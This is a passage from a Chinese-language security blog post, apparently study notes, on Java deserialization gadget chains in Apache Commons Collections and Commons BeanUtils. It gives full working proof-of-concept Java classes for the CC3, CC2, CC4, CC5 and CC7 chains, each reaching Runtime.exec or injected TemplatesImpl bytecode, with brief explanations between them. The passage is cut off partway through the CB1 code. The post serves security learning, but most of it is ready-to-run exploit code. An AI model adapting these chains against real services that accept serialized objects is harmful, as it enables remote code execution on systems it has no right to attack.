class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;<br>import com.sun.org.apache.xalan.internal.xsltc.trax.TrAXFilter;<br>import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;<br>import org.apache.commons.collections.Transformer;<br>import org.apache.commons.collections.functors.ChainedTransformer;<br>import org.apache.commons.collections.functors.ConstantTransformer;<br>import org.apache.commons.collections.functors.InstantiateTransformer;<br>import org.apache.commons.collections.map.LazyMap;<br><br>import javax.xml.transform.Templates;<br>import java.io.*;<br>import java.lang.annotation.Retention;<br>import java.lang.reflect.*;<br>import java.util.HashMap;<br>import java.util.Map;<br><br>public class cc3 &#123;<br>    public  static byte[]  gen_bytescode () throws ClassNotFoundException &#123;<br>        Class clazz = Class.forName(&quot;ysoserial_demo.HelloTemplatesImpl&quot;);<br>        String resource = clazz.getName().replace(&#x27;.&#x27;, &#x27;/&#x27;) + &quot;.class&quot;;<br>        try (InputStream in = clazz.getClassLoader().getResourceAsStream(resource);<br>             ByteArrayOutputStream out = new ByteArrayOutputStream()) &#123;<br>            if (in == null) &#123;<br>                throw new IllegalStateException(&quot;找不到类文件: &quot; + resource);<br>            &#125;<br>            byte[] buf = new byte[4096];<br>            int n;<br>            while ((n = in.read(buf)) != -1) &#123;<br>                out.write(buf, 0, n);<br>            &#125;<br>            return out.toByteArray();<br>        &#125; catch (IOException e) &#123;<br>            throw new RuntimeException(e);<br>        &#125;<br><br>    &#125;<br><br>    public static void main(String[] args) throws NoSuchFieldException, IllegalAccessException, ClassNotFoundException, IOException, NoSuchMethodException, InvocationTargetException, InstantiationException &#123;<br>        byte[] bytes = gen_bytescode();<br>        TemplatesImpl tli =new TemplatesImpl();<br>        Field bytecodes = tli.getClass().getDeclaredField(&quot;_bytecodes&quot;);<br>        bytecodes.setAccessible(true);<br>        bytecodes.set(tli,new byte[][]&#123; bytes &#125;);<br>        Field name = tli.getClass().getDeclaredField(&quot;_name&quot;);<br>        name.setAccessible(true);<br>        name.set(tli,&quot;test&quot;);<br>        Field tfactory = tli.getClass().getDeclaredField(&quot;_tfactory&quot;);<br>        tfactory.setAccessible(true);<br>        tfactory.set(tli,new TransformerFactoryImpl());<br><br><br><br>        Transformer[] transformers = new Transformer[]&#123;<br>                new ConstantTransformer(TrAXFilter.class),<br>                new InstantiateTransformer(<br>                        new Class[] &#123; Templates.class &#125;,<br>                        new Object[] &#123; tli &#125;)<br>        &#125;;<br><br>        Transformer transformerChain = new ChainedTransformer(transformers);<br>        HashMap innerMap =new HashMap();<br>        Map outMap = LazyMap.decorate(innerMap,transformerChain);<br><br>        Class&lt;?&gt; clazz = Class.forName(&quot;sun.reflect.annotation.AnnotationInvocationHandler&quot;);<br>        Constructor&lt;?&gt; constructor = clazz.getDeclaredConstructor(Class.class, Map.class);<br>        constructor.setAccessible(true);<br>        InvocationHandler handler = (InvocationHandler)constructor.newInstance(Retention.class, outMap);<br>        Map proxyMap = (Map) Proxy.newProxyInstance(Map.class.getClassLoader(), new Class[] &#123;Map.class&#125;, handler);<br>        handler = (InvocationHandler) constructor.newInstance(Retention.class,proxyMap);<br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(handler);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>    &#125;<br><br>    &#125;<br><br></code></pre></td></tr></table></figure>
+
+<h2 id="CC2"><a href="#CC2" class="headerlink" title="CC2"></a>CC2</h2><p>为什么会出现cc2,Apache Commons Collections有以下两个分⽀版本</p>
+<ul>
+<li><p>commons-collections:commons-collections</p>
+</li>
+<li><p>org.apache.commons:commons-collections4</p>
+</li>
+</ul>
+<p>前者Commons Collections3.2.1,即前面这些链的依赖；而ysoserial为后者提供了CC2和CC4。</p>
+<p>在后者的LazyMap移除了decorate,之前看过的CommonsCollections1、CommonsCollections3只要修改这个方法后都可以使用</p>
+<p>言归正传</p>
+<blockquote>
+<p>&#x2F;*<br>    Gadget chain:<br>        ObjectInputStream.readObject()<br>            PriorityQueue.readObject()<br>                …<br>                    TransformingComparator.compare()<br>                        InvokerTransformer.transform()<br>                            Method.invoke()<br>                                Runtime.exec()<br> *&#x2F;</p>
+</blockquote>
+<p>关键类是</p>
+<ul>
+<li>java.util.PriorityQueue</li>
+<li>org.apache.commons.collections4.comparators.TransformingComparator</li>
+</ul>
+<p>PriorityQueue#readObject()中调⽤了heapify()⽅法，heapify()中调⽤了siftDown()，siftDown()中调⽤了siftDownUsingComparator()，siftDownUsingComparator()中调⽤的comparator.compare()，于是就连接到上⾯的TransformingComparator，而TransformingComparator中有调⽤transform()⽅法的函数</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br><br>import org.apache.commons.collections4.Transformer;<br>import org.apache.commons.collections4.comparators.TransformingComparator;<br>import org.apache.commons.collections4.functors.ChainedTransformer;<br>import org.apache.commons.collections4.functors.ConstantTransformer;<br>import org.apache.commons.collections4.functors.InvokerTransformer;<br><br>import java.io.*;<br>import java.lang.reflect.Field;<br>import java.util.PriorityQueue;<br><br>public class cc2 &#123;<br>    public static void main(String[] args) throws IOException, ClassNotFoundException, IllegalAccessException, NoSuchFieldException &#123;<br><br><br>        Transformer obj = new ConstantTransformer(Runtime.class);<br>        Transformer tf1 = new InvokerTransformer(&quot;getMethod&quot;, new Class[]&#123;String.class, Class[].class&#125;, new Object[]&#123;&quot;getRuntime&quot;, new Class[0]&#125;);<br>        Transformer tf2 = new InvokerTransformer(&quot;invoke&quot;, new Class[]&#123;Object.class, Object[].class&#125;, new Object[]&#123;null, new Object[0]&#125;);<br>        Transformer tf3 = new InvokerTransformer(&quot;exec&quot;, new Class[]&#123;String.class&#125;, new Object[]&#123;&quot;calc&quot;&#125;);<br>        Transformer[] transformers = new Transformer[]&#123;<br>                obj, tf1, tf2, tf3<br>        &#125;;<br>        Transformer[] fakeTransformers = new Transformer[] &#123;new ConstantTransformer(1)&#125;;<br>        Transformer transformerChain = new ChainedTransformer(fakeTransformers);<br>        TransformingComparator tc = new TransformingComparator(transformerChain);<br>        PriorityQueue pq =new PriorityQueue(2,tc);<br>        pq.add(1);<br>        pq.add(2);<br>        Class clazz = transformerChain.getClass();<br>        Field it = clazz.getDeclaredField(&quot;iTransformers&quot;);<br>        it.setAccessible(true);<br>        it.set(transformerChain,transformers);<br><br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(pq);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>    &#125;<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>这里定义的 fakeTransformers 就是防止本地在未反序列化之前就触发</p>
+<h2 id="CC4"><a href="#CC4" class="headerlink" title="CC4"></a>CC4</h2><blockquote>
+<p>&#x2F;*</p>
+<ul>
+<li><p>Variation on CommonsCollections2 that uses InstantiateTransformer instead of InvokerTransformer.</p>
+<p> *&#x2F;</p>
+</li>
+</ul>
+</blockquote>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;<br>import com.sun.org.apache.xalan.internal.xsltc.trax.TrAXFilter;<br>import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;<br>import org.apache.commons.collections4.Transformer;<br>import org.apache.commons.collections4.comparators.TransformingComparator;<br>import org.apache.commons.collections4.functors.ChainedTransformer;<br>import org.apache.commons.collections4.functors.ConstantTransformer;<br>import org.apache.commons.collections4.functors.InstantiateTransformer;<br><br>import javax.xml.transform.Templates;<br>import java.io.*;<br>import java.lang.reflect.Field;<br>import java.util.PriorityQueue;<br><br>public class cc4 &#123;<br>    public static byte[]  gen_bytescode () throws ClassNotFoundException &#123;<br>        String resource = &quot;ysoserial_demo/HelloTemplatesImpl.class&quot;;<br>    try (InputStream in = cc4.class.getClassLoader().getResourceAsStream(resource);<br>         ByteArrayOutputStream out = new ByteArrayOutputStream()) &#123;<br>        if (in == null) &#123;<br>            throw new IllegalStateException(&quot;找不到类文件: &quot; + resource);<br>        &#125;<br>        byte[] buf = new byte[4096];<br>        int n;<br>        while ((n = in.read(buf)) != -1) &#123;<br>            out.write(buf, 0, n);<br>        &#125;<br>        return out.toByteArray();<br>    &#125; catch (IOException e) &#123;<br>        throw new RuntimeException(e);<br>    &#125;<br><br>&#125;<br>    public static void main(String[] args) throws ClassNotFoundException, NoSuchFieldException, IllegalAccessException, IOException &#123;<br>        TemplatesImpl tli =new TemplatesImpl();<br>        byte[] bytes = gen_bytescode();<br>        Field bytecodes = tli.getClass().getDeclaredField(&quot;_bytecodes&quot;);<br>        bytecodes.setAccessible(true);<br>        bytecodes.set(tli,new byte[][]&#123; bytes &#125;);<br>        Field name = tli.getClass().getDeclaredField(&quot;_name&quot;);<br>        name.setAccessible(true);<br>        name.set(tli,&quot;test&quot;);<br>        Field tfactory = tli.getClass().getDeclaredField(&quot;_tfactory&quot;);<br>        tfactory.setAccessible(true);<br>        tfactory.set(tli,new TransformerFactoryImpl());<br><br>        Transformer tr1 =new ConstantTransformer(TrAXFilter.class);<br>        Transformer tr2 =new InstantiateTransformer(new Class[] &#123; Templates.class &#125;, new Object[] &#123; tli &#125;);<br>        Transformer[] transformers =new Transformer[]&#123;<br>                tr1,tr2<br>        &#125;;<br>        Transformer[] fakeTransformers = new Transformer[] &#123;new ConstantTransformer(1)&#125;;<br>        Transformer transformerChain = new ChainedTransformer(fakeTransformers);<br>        TransformingComparator tc = new TransformingComparator(transformerChain);<br>        PriorityQueue pq =new PriorityQueue(2,tc);<br>        pq.add(1);<br>        pq.add(2);<br>        Class clazz = transformerChain.getClass();<br>        Field it = clazz.getDeclaredField(&quot;iTransformers&quot;);<br>        it.setAccessible(true);<br>        it.set(transformerChain,transformers);<br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(pq);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>        <br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<h2 id="CC5"><a href="#CC5" class="headerlink" title="CC5"></a>CC5</h2><blockquote>
+<p>&#x2F;*<br>    Gadget chain:<br>        ObjectInputStream.readObject()<br>            BadAttributeValueExpException.readObject()<br>                TiedMapEntry.toString()<br>                    LazyMap.get()<br>                        ChainedTransformer.transform()<br>                            ConstantTransformer.transform()<br>                            InvokerTransformer.transform()<br>                                Method.invoke()<br>                                    Class.getMethod()<br>                            InvokerTransformer.transform()<br>                                Method.invoke()<br>                                    Runtime.getRuntime()<br>                            InvokerTransformer.transform()<br>                                Method.invoke()<br>                                    Runtime.exec()<br>This only works in JDK 8u76 and WITHOUT a security manager</p>
+</blockquote>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import org.apache.commons.collections.Transformer;<br>import org.apache.commons.collections.functors.ChainedTransformer;<br>import org.apache.commons.collections.functors.ConstantTransformer;<br>import org.apache.commons.collections.functors.InvokerTransformer;<br>import org.apache.commons.collections.keyvalue.TiedMapEntry;<br>import org.apache.commons.collections.map.LazyMap;<br><br>import javax.management.BadAttributeValueExpException;<br>import java.io.*;<br>import java.lang.reflect.Field;<br>import java.util.HashMap;<br>import java.util.Map;<br><br>public class cc5 &#123;<br>    public static void main(String[] args) throws IOException, ClassNotFoundException, NoSuchFieldException, IllegalAccessException &#123;<br>        Transformer obj=  new ConstantTransformer(Runtime.class);<br>        Transformer tf1 = new InvokerTransformer(&quot;getMethod&quot;,new Class[] &#123;String.class, Class[].class &#125;,new Object[] &#123;&quot;getRuntime&quot;, new Class[0]&#125;);<br>        Transformer tf2 = new InvokerTransformer(&quot;invoke&quot;,new Class[] &#123;Object.class, Object[].class&#125;,new Object[] &#123;null, new Object[0]&#125;);<br>        Transformer tf3 = new InvokerTransformer(&quot;exec&quot;,new Class[]&#123;String.class&#125;,new Object[]&#123;&quot;calc&quot;&#125;);<br>        Transformer[] transformers =new Transformer[]&#123;<br>                obj,tf1,tf2,tf3<br>        &#125;;<br>        Transformer[] fakeTransformers = new Transformer[] &#123;new ConstantTransformer(1)&#125;;<br>        Transformer transformerChain =new ChainedTransformer(fakeTransformers);<br>        Map innerMap = new HashMap();<br>        Map outMap = LazyMap.decorate(innerMap,transformerChain);<br>        TiedMapEntry tme =new TiedMapEntry(outMap,&quot;xxx&quot;);<br>        BadAttributeValueExpException bave = new BadAttributeValueExpException(null);<br>        Field valField = BadAttributeValueExpException.class.getDeclaredField(&quot;val&quot;);<br>        valField.setAccessible(true);<br>        valField.set(bave, tme);<br><br>        outMap.remove(&quot;xxx&quot;);<br>        Class clazz = transformerChain.getClass();<br>        Field it = clazz.getDeclaredField(&quot;iTransformers&quot;);<br>        it.setAccessible(true);<br>        it.set(transformerChain,transformers);<br><br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(bave);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br>    &#125;<br>&#125;<br><br></code></pre></td></tr></table></figure>
+
+<p>在编写poc有几个要注意的地方，首先我一开始直接<code>BadAttributeValueExpException bave =new BadAttributeValueExpException(tme);</code>    原因是BadAttributeValueExpException 的构造器将传入的值直接toSring转换为字符串，在调用readObject时val 就是字符串而不是 object;因此应该用反射</p>
+<p>其次我没有remove，原因是LazyMap.get(key)的原理</p>
+<blockquote>
+<p>public Object get(Object key) {<br>    if (!map.containsKey(key)) {       &#x2F;&#x2F;  key 不在 innerMap 中才调 transform<br>        Object value &#x3D; factory.transform(key);<br>        map.put(key, value);<br>        return value;<br>    }<br>    return map.get(key);<br>}</p>
+</blockquote>
+<h2 id="CC7"><a href="#CC7" class="headerlink" title="CC7"></a>CC7</h2><blockquote>
+<p>&#x2F;*<br>    Payload method chain:</p>
+<p>java.util.Hashtable.readObject<br>java.util.Hashtable.reconstitutionPut<br>org.apache.commons.collections.map.AbstractMapDecorator.equals<br>java.util.AbstractMap.equals<br>org.apache.commons.collections.map.LazyMap.get<br>org.apache.commons.collections.functors.ChainedTransformer.transform<br>org.apache.commons.collections.functors.InvokerTransformer.transform<br>java.lang.reflect.Method.invoke<br>sun.reflect.DelegatingMethodAccessorImpl.invoke<br>sun.reflect.NativeMethodAccessorImpl.invoke<br>sun.reflect.NativeMethodAccessorImpl.invoke0<br>java.lang.Runtime.exec</p>
+<p>*&#x2F;</p>
+</blockquote>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import org.apache.commons.collections.Transformer;<br>import org.apache.commons.collections.functors.ChainedTransformer;<br>import org.apache.commons.collections.functors.ConstantTransformer;<br>import org.apache.commons.collections.functors.InvokerTransformer;<br>import org.apache.commons.collections.map.LazyMap;<br><br>import java.io.*;<br>import java.lang.reflect.Field;<br>import java.util.HashMap;<br>import java.util.Hashtable;<br>import java.util.Map;<br><br>public class cc7 &#123;<br>    public static void main(String[] args) throws IOException, ClassNotFoundException, NoSuchFieldException, IllegalAccessException &#123;<br><br>        Transformer obj=  new ConstantTransformer(Runtime.class);<br>        Transformer tf1 = new InvokerTransformer(&quot;getMethod&quot;,new Class[] &#123;String.class, Class[].class &#125;,new Object[] &#123;&quot;getRuntime&quot;, new Class[0]&#125;);<br>        Transformer tf2 = new InvokerTransformer(&quot;invoke&quot;,new Class[] &#123;Object.class, Object[].class&#125;,new Object[] &#123;null, new Object[0]&#125;);<br>        Transformer tf3 = new InvokerTransformer(&quot;exec&quot;,new Class[]&#123;String.class&#125;,new Object[]&#123;&quot;calc&quot;&#125;);<br>        Transformer[] transformers =new Transformer[]&#123;<br>                obj,tf1,tf2,tf3<br>        &#125;;<br>        Transformer[] fakerformers =new Transformer[]&#123;&#125;;<br>        Transformer transformerChain =new ChainedTransformer(fakerformers);<br>        HashMap innerMap1 =new HashMap();<br>        HashMap innerMap2 =new HashMap();<br>        Map lazyMap1 = LazyMap.decorate(innerMap1, transformerChain);<br>        lazyMap1.put(&quot;yy&quot;, 1);<br>        Map lazyMap2 = LazyMap.decorate(innerMap2, transformerChain);<br>        lazyMap2.put(&quot;zZ&quot;, 1);<br>        Hashtable hashtable = new Hashtable();<br>        hashtable.put(lazyMap1, 1);<br>        hashtable.put(lazyMap2, 2);<br><br>        Class clazz = transformerChain.getClass();<br>        Field it = clazz.getDeclaredField(&quot;iTransformers&quot;);<br>        it.setAccessible(true);<br>        it.set(transformerChain,transformers);<br><br>        lazyMap2.remove(&quot;yy&quot;);<br>        //序列化<br>        ByteArrayOutputStream baos = new ByteArrayOutputStream();<br>        ObjectOutputStream oos = new ObjectOutputStream(baos);<br>        oos.writeObject(hashtable);<br>        oos.close();<br>        //反序列化<br>        ByteArrayInputStream bais = new ByteArrayInputStream(baos.toByteArray());<br>        ObjectInputStream ois = new ObjectInputStream(bais);<br>        ois.readObject();<br>        ois.close();<br><br><br>    &#125;<br>&#125;<br><br></code></pre></td></tr></table></figure>
+
+<p>有几个注意的点</p>
+<p>其一，让hash值相等; key与value的分别计算并异或,value可以设置相同</p>
+<blockquote>
+<p>public final int hashCode() {<br>    return Objects.hashCode(key) ^ Objects.hashCode(value);<br>}</p>
+</blockquote>
+<p>那么key呢？由于key是String类型</p>
+<p>由于调用的是String.hashCode()</p>
+<blockquote>
+<p>public int hashCode() {<br>    int h &#x3D; hash;<br>    if (h &#x3D;&#x3D; 0 &amp;&amp; value.length &gt; 0) {<br>        char val[] &#x3D; value;</p>
+<p>for (int i &#x3D; 0; i &lt; value.length; i++) {<br>    h &#x3D; 31 * h + val[i];<br>}<br>hash &#x3D; h;</p>
+<p>}<br>return h;</p>
+<p>}</p>
+</blockquote>
+<p>简单分析，主要是<code>31 * h + val[i];</code>  </p>
+<p>对于”yy”   ①h&#x3D;31*0+121    ②h&#x3D;121*  31+ 121 </p>
+<p>对于”zZ”    ①h&#x3D;31*0+122   ②h&#x3D;122* 31 + 90</p>
+<p>这样二者的hash值相等</p>
+<p>其二，为什么最后lazyMap2.remove(“yy”);</p>
+<p>为了满足m.size() &#x3D; size()</p>
+<p><img src="/./../images/image-20261021110231324.png" alt="image-20261021110231324"></p>
+<h2 id="CB1"><a href="#CB1" class="headerlink" title="CB1"></a>CB1</h2><p>在TemplatesImpl的getOutputProperties方法里面也调用了newTransformer，由此衍生出了CB的利用链</p>
+<p>CB1链依赖的就是org.apache.commons.beanutils.BeanComparator；和CC2一个很大区别在于CB1用的是BeanComparator而不是TransformingComparator</p>
+<blockquote>
+<p>&#x2F;*<br>    Gadget chain:<br>    PropertyUtils.getProperty(bean, name)          </p>
+<p>​      └─ PropertyUtilsBean.getInstance().getProperty(bean, name)    </p>
+<p>​                   └─ PropertyUtilsBean.getNestedProperty(bean, name)      </p>
+<p>​                       └─ PropertyUtilsBean.getSimpleProperty(bean, name)          </p>
+<p>​                               ├─ getPropertyDescriptor(bean, name)   → Introspector 找 PropertyDescriptor           </p>
+<p>​                              └─ getReadMethod(…)  → 拿到 getter 的 Method 对象             </p>
+<p>​                              └─ invokeMethod(readMethod, bean, EMPTY_OBJECT_ARRAY)                </p>
+<p>​                                   └─ Method.invoke(bean)                   </p>
+<p>​                                      └─ TemplatesImpl.getOutputProperties()<br>*&#x2F;</p>
+</blockquote>
+<p>commons-beanutils中提供了一个静态方法 PropertyUtils.getProperty，让使用者可以直接调用任 意JavaBean的getter方法</p>
+<p>比如，Cat是一个最简单的JavaBean类</p>
+<blockquote>
+<p>final public class Cat {  </p>
+<p> private String name &#x3D; “catalina”;   </p>
+<p>public String getName() {     return name;  }  </p>
+<p> public void setName(String name) {     this.name &#x3D; name;  }</p>
+<p> }</p>
+</blockquote>
+<p>它包含一个私有属性name，和读取和设置这个属性的两个方法，又称为getter和setter。其中，getter 的方法名以get开头，setter的方法名以set开头，全名符合骆驼式命名法（Camel-Case）</p>
+<p><code>PropertyUtils.getProperty(new Cat(), &quot;name&quot;);</code></p>
+<p>此时，commons-beanutils会自动找到name属性的getter方法，也就是 getName ，然后调用，获得返 回值</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package ysoserial_demo;<br><br>import java.io.*;<br>import java.lang.reflect.Field;<br>import java.util.PriorityQueue;<br>import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;<br>import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;<br>import org.apache.commons.beanutils.BeanComparator;<br><br>public class cb1 &#123;<br>    public static void setFieldValue(Object obj, String fieldName, Object<br>            value) throws Exception &#123;<br>        Field field = obj.getClass().getDeclaredField(fieldName);<br>        field.setAccessible(true);<br>        field.set(obj, value);<br>    &#125;<br>    public  static byte[]  gen_bytescode () throws ClassNotFoundException &#123;<br>        Class clazz = Class.forName(&quot;ysoserial_demo.HelloTemplatesImpl&quot;);<br>        String resource = clazz.getName().replace(&#x27;.&#x27;, &#x27;/&#x27;) + &quot;.class&quot;;<br>        try (InputStream in = 